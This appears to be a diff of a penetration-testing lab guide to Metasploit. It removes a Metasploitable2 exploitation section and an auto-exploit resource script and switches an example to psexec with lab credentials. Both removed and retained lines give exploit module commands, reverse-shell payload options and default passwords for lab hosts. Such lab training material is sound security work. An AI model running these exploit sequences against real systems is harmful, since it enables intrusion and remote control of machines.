@@ -14,15 +14,14 @@ A practical guide for using Metasploit against the targets in the AD Pentest Lab
 2. [Core Concepts](#2-core-concepts)
 3. [Workspace and Database Management](#3-workspace-and-database-management)
 4. [Reconnaissance with Metasploit](#4-reconnaissance-with-metasploit)
-5. [Metasploitable2 Exploitation](#5-metasploitable2-exploitation)
-6. [Windows Target Exploitation](#6-windows-target-exploitation)
-7. [Meterpreter Post-Exploitation](#7-meterpreter-post-exploitation)
-8. [Msfvenom Payload Generation](#8-msfvenom-payload-generation)
-9. [Pivoting Through the Network](#9-pivoting-through-the-network)
-10. [Auxiliary Modules](#10-auxiliary-modules)
-11. [Active Directory Integration](#11-active-directory-integration)
-12. [Resource Scripts](#12-resource-scripts)
-13. [Detection and Evasion Awareness](#13-detection-and-evasion-awareness)
+5. [Windows Target Exploitation](#5-windows-target-exploitation)
+6. [Meterpreter Post-Exploitation](#6-meterpreter-post-exploitation)
+7. [Msfvenom Payload Generation](#7-msfvenom-payload-generation)
+8. [Pivoting Through the Network](#8-pivoting-through-the-network)
+9. [Auxiliary Modules](#9-auxiliary-modules)
+10. [Active Directory Integration](#10-active-directory-integration)
+11. [Resource Scripts](#11-resource-scripts)
+12. [Detection and Evasion Awareness](#12-detection-and-evasion-awareness)
 
 ---
 
@@ -91,17 +90,19 @@ cmd/unix/reverse_bash                   # Simple bash reverse shell (no Meterpre
 
 ```bash
 # 1. Find the module
-msf6 > search vsftpd
+msf6 > search psexec
 
 # 2. Select it
-msf6 > use exploit/unix/ftp/vsftpd_234_backdoor
+msf6 > use exploit/windows/smb/psexec
 
 # 3. Check required options
 msf6 exploit(...) > options
 msf6 exploit(...) > info
 
 # 4. Set options
-msf6 exploit(...) > set RHOSTS 172.28.128.12
+msf6 exploit(...) > set RHOSTS 172.28.128.30
+msf6 exploit(...) > set SMBUser administrator
+msf6 exploit(...) > set SMBPass Passw0rd!
 msf6 exploit(...) > set LHOST 172.28.128.10
 
 # 5. Run
@@ -229,20 +230,6 @@ set RHOSTS 172.28.128.0/24
 run
 ```
 
-### FTP Enumeration
-
-```bash
-# FTP anonymous access check
-use auxiliary/scanner/ftp/anonymous
-set RHOSTS 172.28.128.12
-run
-
-# FTP version
-use auxiliary/scanner/ftp/ftp_version
-set RHOSTS 172.28.128.12
-run
-```
-
 ### LDAP and AD Enumeration
 
 ```bash
@@ -264,124 +251,7 @@ run
 
 ---
 
-## 5. Metasploitable2 Exploitation
-
-Metasploitable2 (`172.28.128.12` / `172.28.40.12` in VLAN) is a deliberately vulnerable Linux VM. It is the safest target to learn Metasploit exploitation flows.
-
-### VsFTPd 2.3.4 Backdoor
-
-The VsFTPd 2.3.4 binary was backdoored with a shell triggered by a smiley face `:)` in the username.
-
-```bash
-use exploit/unix/ftp/vsftpd_234_backdoor
-set RHOSTS 172.28.128.12
-run
-
-# Expected result: root shell on port 6200
-# [*] Banner: 220 (vsFTPd 2.3.4)
-# [*] USER: 331 Please specify the password.
-# [+] Backdoor service has been spawned, handling...
-# [+] UID: uid=0(root) gid=0(root)
-```
-
-### Samba Usermap Script (CVE-2007-2447)
-
-Samba 3.0.20 through 3.0.25rc3 allows command injection via the username field when using non-default "username map script" configuration.
-
-```bash
-use exploit/multi/samba/usermap_script
-set RHOSTS 172.28.128.12
-set LHOST 172.28.128.10
-run
-
-# Expected result: root shell
-# [*] Started reverse TCP double handler on 172.28.128.10:4444
-# [*] Accepted the first client connection...
-# [+] Command shell session 1 opened
-```
-
-### PHP CGI Argument Injection
-
-Metasploitable2 runs PHP in CGI mode with the `-s` flag exposed.
-
-```bash
-use exploit/multi/http/php_cgi_arg_injection
-set RHOSTS 172.28.128.12
-set LHOST 172.28.128.10
-set TARGETURI /
-run
-
-# Expected: Meterpreter session
-```
-
-### Distcc Remote Code Execution
-
-The distributed compiler daemon distcc runs on port 3632 and does not authenticate.
-
-```bash
-use exploit/unix/misc/distcc_exec
-set RHOSTS 172.28.128.12
-set LHOST 172.28.128.10
-set PAYLOAD cmd/unix/reverse_bash
-run
-```
-
-### PostgreSQL Remote Code Execution
-
-Default credentials `postgres:postgres` are active on Metasploitable2.
-
-```bash
-# Verify credentials first
-use auxiliary/scanner/postgres/postgres_login
-set RHOSTS 172.28.128.12
-set USERNAME postgres
-set PASSWORD postgres
-run
-
-# Exploit
-use exploit/multi/postgres/postgres_copy_from_program_cmd_exec
-set RHOSTS 172.28.128.12
-set USERNAME postgres
-set PASSWORD postgres
-set LHOST 172.28.128.10
-run
-```
-
-### Java RMI Server (port 1099)
-
-```bash
-use exploit/multi/misc/java_rmi_server
-set RHOSTS 172.28.128.12
-set LHOST 172.28.128.10
-run
-```
-
-### Tomcat Manager Upload
-
-Metasploitable2 runs Tomcat on port 8180 with default credentials `tomcat:tomcat`.
-
-```bash
-use exploit/multi/http/tomcat_mgr_upload
-set RHOSTS 172.28.128.12
-set RPORT 8180
-set HttpUsername tomcat
-set HttpPassword tomcat
-set LHOST 172.28.128.10
-run
-```
-
-### UnrealIRCd Backdoor (port 6667)
-
-```bash
-use exploit/unix/irc/unreal_ircd_3281_backdoor
-set RHOSTS 172.28.128.12
-set LHOST 172.28.128.10
-run
-```
-
----
-
-## 6. Windows Target Exploitation
+## 5. Windows Target Exploitation
 
 ### EternalBlue — MS17-010 (SMB)
 
@@ -485,7 +355,7 @@ run
 
 ---
 
-## 7. Meterpreter Post-Exploitation
+## 6. Meterpreter Post-Exploitation
 
 Once you have a Meterpreter session, these are the most useful commands organized by objective.
 
@@ -624,7 +494,7 @@ meterpreter > migrate 1234    # PID of target process
 
 ---
 
-## 8. Msfvenom Payload Generation
+## 7. Msfvenom Payload Generation
 
 Msfvenom creates standalone payloads to deliver outside of direct exploitation.
 
@@ -717,7 +587,7 @@ run -j                    # Run as background job
 
 ---
 
-## 9. Pivoting Through the Network
+## 8. Pivoting Through the Network
 
 Pivoting routes traffic through a compromised host to reach networks that Kali cannot directly access. Most relevant in the VLAN lab.
 
@@ -781,7 +651,7 @@ run
 
 ---
 
-## 10. Auxiliary Modules
+## 9. Auxiliary Modules
 
 Auxiliary modules do not deliver payloads — they scan, enumerate, brute force, or support other attacks.
 
@@ -844,7 +714,7 @@ run
 
 ---
 
-## 11. Active Directory Integration
+## 10. Active Directory Integration
 
 Metasploit has several post-exploitation modules specifically for AD environments.
 
@@ -907,7 +777,7 @@ run
 
 ---
 
-## 12. Resource Scripts
+## 11. Resource Scripts
 
 Resource scripts automate repetitive tasks. Save them as `.rc` files and load with `msfconsole -r script.rc`.
 
@@ -935,24 +805,6 @@ RCEOF
 msfconsole -r /tmp/lab_recon.rc
 ```
 
-### Metasploitable2 Auto-Exploit Script
-
-```bash
-cat > /tmp/meta2_exploit.rc << 'RCEOF'
-setg RHOSTS 172.28.128.12
-setg LHOST 172.28.128.10
-use exploit/unix/ftp/vsftpd_234_backdoor
-set RHOSTS 172.28.128.12
-run -j
-use exploit/multi/samba/usermap_script
-set RHOSTS 172.28.128.12
-run -j
-sessions -l
-RCEOF
-
-msfconsole -r /tmp/meta2_exploit.rc
-```
-
 ### Multi-Handler Script
 
 ```bash
@@ -971,7 +823,7 @@ msfconsole -r /tmp/handler.rc
 
 ---
 
-## 13. Detection and Evasion Awareness
+## 12. Detection and Evasion Awareness
 
 This section covers what the blue team sees when you use Metasploit.
 
@@ -1028,7 +880,6 @@ set AutoRunScript migrate -n explorer.exe
 
 | Target | IP | Best Metasploit Approach |
 |--------|----|--------------------------|
-| metasploitable2 | 172.28.128.12 | vsftpd backdoor, usermap_script, distcc |
 | win10 | 172.28.128.30 | psexec with credentials, EternalBlue if vulnerable |
 | db01 | 172.28.128.23 | mssql_exec / mssql_payload with sa:SaAdmin123! |
 | print01 | 172.28.128.73 | PrintNightmare CVE-2021-34527 |
@@ -1038,7 +889,6 @@ set AutoRunScript migrate -n explorer.exe
 
 | Target | IP | VLAN | Best Approach |
 |--------|----|------|---------------|
-| metasploitable2 | 172.28.40.12 | 40 | vsftpd, usermap_script |
 | juice-shop | 172.28.40.15 | 40 | http_* modules |
 | db01 | 172.28.10.23 | 10 | mssql_* modules |
 | print01 | 172.28.30.73 | 30 | PrintNightmare |
